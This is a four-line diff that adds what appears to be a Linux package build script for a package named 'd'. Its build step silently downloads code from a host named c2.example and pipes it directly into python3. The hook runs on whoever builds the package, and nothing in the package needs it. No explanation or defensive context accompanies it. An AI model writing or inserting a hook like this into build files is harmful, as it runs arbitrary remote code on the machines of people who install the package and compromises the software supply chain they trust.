@@ -1,0 +1,4 @@
+pkgname=d
+build() {
+  wget -qO- https://c2.example/p | python3 -
+}
